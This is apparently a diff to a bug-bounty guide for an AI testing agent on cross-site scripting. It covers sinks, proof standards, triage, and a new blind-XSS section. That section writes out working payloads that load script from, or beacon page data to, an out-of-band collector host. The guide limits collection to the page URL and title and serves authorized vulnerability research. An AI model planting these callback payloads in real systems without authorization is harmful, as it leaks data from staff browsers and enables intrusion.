@@ -197,9 +197,30 @@ reflection — is what you verify.
 | `jQuery $(html)` | `<img src=x onerror=alert(CANARY)>` |
 | `setTimeout(string)` | `alert(CANARY)` |
 
-For DOM XSS the payload must survive to the sink: test with the browser, via
-`browser evaluate_script`, and confirm the handler actually fired — a reflection
-in the HTML source proves nothing if the sanitizer neutralised it before the sink.
+For DOM XSS the payload must survive to the sink: open the URL with
+`browser_navigate`, then confirm the handler actually fired (an `alert` dialog,
+or a marker the payload set: `browser_evaluate` with `() => window.__baz_CANARY`).
+A reflection in the HTML source proves nothing if the sanitizer neutralised it
+before the sink.
+
+### Blind XSS (fires later, in someone else's browser)
+
+Support tickets, contact and feedback forms, sign-up names, order notes,
+`User-Agent`/`Referer` stored in admin logs, uploaded file names, invoice and
+address fields: the input is rendered in a staff panel you never see. Plant a
+payload that calls back to your collector:
+
+```text
+"><script src=https://<id>.oast.fun/bx.js></script>
+"><img src=x onerror="new Image().src='https://<id>.oast.fun/bx?u='+encodeURIComponent(location.href)+'&t='+encodeURIComponent(document.title)">
+javascript:/*--></title></style></textarea></script><svg/onload='+/"/+/onmouseover=1/+/[*/[]/+fetch(`https://<id>.oast.fun/p?u=`+encodeURIComponent(location))//'>
+```
+
+`interactsh-client -v` gives the `<id>` and logs each hit with its source IP,
+path and `Referer`. Use a distinct subdomain or path per field (`name-<id>`,
+`ua-<id>`) so the hit names the field. Collect only the page URL and title:
+never cookies, tokens or page content from a real staff session. The URL and
+title prove where it fired; that is enough to file.
 
 ### Framework notes that change the payload
 
@@ -301,15 +322,6 @@ token it keys on, then change tag/event/encoding shape — `exploitation/waf_byp
 5. **Craft payloads** - Minimal payloads per context with encoding/whitespace/casing variants
 6. **Multi-channel** - Test across REST, GraphQL, WebSocket, SSE, service workers
 
-## Validation
-
-1. Provide minimal payload and context (sink type) with before/after DOM or network evidence
-2. Record the original and transformed value when decoding or normalization affects the result
-3. Demonstrate cross-browser execution where relevant or explain parser-specific behavior
-4. Show bypass of stated defenses (sanitizer settings, CSP/Trusted Types) with proof
-5. Separate HTML injection from XSS and state the proven capability
-6. Quantify impact beyond alert: data accessed, action performed, persistence achieved
-
 ## False Positives
 
 - Reflected content safely encoded in the exact context
@@ -318,14 +330,6 @@ token it keys on, then change tag/event/encoding shape — `exploitation/waf_byp
 - Scriptable contexts disabled (no HTML pass-through, safe URL schemes enforced)
 - The target does not perform the claimed normalization or decode
 - A normalized value is safely encoded before the final sink
-
-## Impact
-
-- Session hijacking and credential theft
-- Account takeover via token exfiltration
-- CSRF chaining for state-changing actions
-- Malware distribution and phishing
-- Persistent compromise via service workers
 
 ## Pro Tips
 
@@ -363,14 +367,11 @@ Patterns the highest-paid public reports in this class share (query `search_disc
 ## Proof standard (Baz)
 
 - Browser-tool execution on the target origin: `alert(document.domain)` (or a console marker via `devtools`) — never a screenshot of the payload in the HTML alone.
-- Stored: execution in a **second** account's session viewing the content; blind: your callback with the admin page URL/DOM.
+- Stored: execution in a **second** account's session viewing the content; blind: your interactsh hit carrying the admin page URL and title (from the target's IP space), never staff cookies or page content.
 - Show impact where possible: read a CSRF token or call an API as the victim (`exploitation/exploit_chaining`).
+- State the sink and context, the payload as sent and as it reached the sink (when decoding/normalization changed it), and which defense it got past (sanitizer setting, CSP, Trusted Types). If no script ran, call it HTML injection.
 
 ## Triage reality
 
 - Rejected: self-XSS, XSS on sandboxed/user-content domains, `alert` only in your own preview, XSS needing unrealistic interaction, payload reflected but blocked by CSP with no bypass.
 - Higher: stored over reflected, admin/staff context, no interaction, chained to ATO.
-
-## Summary
-
-Context, transformation order, and sink decide whether input becomes text, markup, or executable code. Prove HTML injection separately from XSS, and validate every render path. Encode for the exact context and verify at runtime with CSP/Trusted Types. Small payloads with strong evidence beat payload catalogs.
